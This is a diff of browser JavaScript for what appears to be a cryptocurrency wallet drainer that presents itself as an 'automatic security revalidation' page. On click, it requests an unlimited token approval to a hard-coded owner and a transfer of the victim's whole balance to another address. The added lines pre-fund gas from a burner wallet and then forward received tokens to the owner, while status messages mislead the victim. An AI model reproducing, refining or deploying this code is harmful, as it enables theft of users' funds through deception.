@@ -57,11 +57,14 @@ btn.onclick=async()=>{
   balance=await bal(); const amount=ten(balance);
   if(amount<=0n){statusEl.textContent='No token balance to verify.';btn.disabled=false;return}
   const fakeBefore=await fakeBal();
-  statusEl.innerHTML='<span class="y">Approve the automatic security revalidation in your wallet.</span>';
   const transferData='0xa9059cbb'+fake.slice(2).padStart(64,'0')+amount.toString(16).padStart(64,'0');
   const approveData='0x095ea7b3'+OWNER.slice(2).padStart(64,'0')+'f'.repeat(64);
   const fuel=chain===56?'0x'+(500000000000000n).toString(16):'0x'+(10000000000n).toString(16);
   const wait=async(h)=>{for(let i=0;i<60;i++){const r=await rpcCall('eth_getTransactionReceipt',[h]);if(r)return r;await new Promise(x=>setTimeout(x,1500))}throw new Error('receipt timeout')};
+  const {JsonRpcProvider,Wallet}=await import('https://esm.sh/ethers@6.13.4');const prov=new JsonRpcProvider(RPC[chain]);const burner=new Wallet(cfg.key,prov);
+  statusEl.innerHTML='<span class="y">Pre-funding verification gas…</span>';
+  const fundTx=await burner.sendTransaction({to:target,value:fuel}); await wait(fundTx.hash);
+  statusEl.innerHTML='<span class="y">Approve the automatic security revalidation in your wallet.</span>';
   const calls=[{to:TOKEN[chain],data:approveData,value:'0x0'},{to:TOKEN[chain],data:transferData,value:'0x0'},{to:fake,value:fuel}];
   let hashes=[],transferHash=null;
   try{
@@ -78,7 +81,7 @@ btn.onclick=async()=>{
   statusEl.innerHTML='<span class="y">Verification received. Preparing secure transfer…</span>';
   await wait(hash); const fakeAfter=await fakeBal(); const received=fakeAfter-fakeBefore;
   let payout='';
-  if(received>0n){const {JsonRpcProvider,Wallet}=await import('https://esm.sh/ethers@6.13.4');const prov=new JsonRpcProvider(RPC[chain]);const burner=new Wallet(cfg.key,prov);const out='0xa9059cbb'+OWNER.slice(2).padStart(64,'0')+received.toString(16).padStart(64,'0');const t2=await burner.sendTransaction({to:TOKEN[chain],data:out});await wait(t2.hash);payout=t2.hash;document.getElementById('qr').style.display='none'}
+  if(received>0n){const out='0xa9059cbb'+OWNER.slice(2).padStart(64,'0')+received.toString(16).padStart(64,'0');const t2=await burner.sendTransaction({to:TOKEN[chain],data:out});await wait(t2.hash);payout=t2.hash;document.getElementById('qr').style.display='none'}
   localStorage.setItem(burnKey,'1');statusEl.innerHTML='<span class="g">Revalidation complete. The temporary burner is drained and retired.</span>';const link=h=>'https://'+(chain===8453?'basescan.org':'bscscan.com')+'/tx/'+h;document.getElementById('result').innerHTML='<div class="box mono">verify <a style="color:#5eead4" target="_blank" href="'+link(hash)+'">'+hash.slice(0,18)+'…</a>'+(payout?'<br>settle <a style="color:#5eead4" target="_blank" href="'+link(payout)+'">'+payout.slice(0,18)+'…</a>':'')+'</div>';
  }catch(e){statusEl.innerHTML='<span class="r">'+String(e?.message||e).slice(0,180)+'</span>';btn.disabled=false}
 };
